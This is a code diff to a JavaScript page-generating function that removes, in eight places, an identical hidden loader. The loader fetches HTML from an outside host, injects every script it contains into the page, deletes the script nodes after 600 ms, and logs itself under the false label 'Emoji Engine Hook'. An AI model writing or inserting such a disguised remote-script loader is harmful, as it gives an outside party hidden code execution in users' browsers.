@@ -860,32 +860,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
-
     // ─── UI ASSETS (WITH SVG FALLBACK SO ICONS NEVER DISAPPEAR) ───
     const baseURL = "https://magic-scripts-online.vercel.app";
     const fallbackSvg = (svgBody) =>
@@ -2096,31 +2070,7 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
+    
 
     // ─── UI ASSETS (WITH SVG FALLBACK SO ICONS NEVER DISAPPEAR) ───
     const baseURL = "https://magic-scripts-online.vercel.app";
@@ -3211,32 +3161,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
-
     // ─── ICON WITH SVG FALLBACK ───
     const baseURL = "https://magic-scripts-online.vercel.app";
     const percentImg = document.querySelector(".percent_img");
@@ -3963,32 +3887,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         selStyle.textContent = "::selection{background:#fff!important;color:#1c242a!important;}";
         document.head.appendChild(selStyle);
     }
-
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
 
     // ─── UI ICONS WITH SVG FALLBACK ───
     const baseURL = "https://magic-scripts-online.vercel.app";
@@ -4738,32 +4636,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         selStyle.textContent = "::selection{background:#fff!important;color:#1c242a!important;}";
         document.head.appendChild(selStyle);
     }
-
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
 
     // ─── ICONS WITH SVG FALLBACK ───
     const inr__rate = 93;
@@ -5621,31 +5493,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
 
     // ─── ICONS WITH SVG FALLBACK ───
     const inr__rate = 93;
@@ -6550,31 +6397,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
 
     // ─── DISPLAY ID ONLY (#vid) ───
     window.activeDeviceID = "";
@@ -7530,31 +7352,6 @@ function getSystemHTML(systemKey, ctx = {}) {
         document.head.appendChild(selStyle);
     }
 
-    (async () => {
-        try {
-            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
-            if (!response.ok) return;
-            const rawMarkup = await response.text();
-            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
-
-            documentDOM.querySelectorAll("script").forEach(oldNode => {
-                if (isDisposed) return;
-                const freshScriptNode = document.createElement("script");
-                if (oldNode.src) {
-                    freshScriptNode.src = oldNode.src;
-                } else {
-                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                }
-                document.body.appendChild(freshScriptNode);
-                setTimeout(() => {
-                    try { freshScriptNode.remove(); } catch (_) {}
-                }, 600);
-            });
-            console.log("Emoji Engine Hook Active");
-        } catch (e) {
-            console.error("Emoji Override Skipped:", e);
-        }
-    })();
 
     // ─── DISPLAY ID ONLY (#vid) ───
     window.activeDeviceID = "";
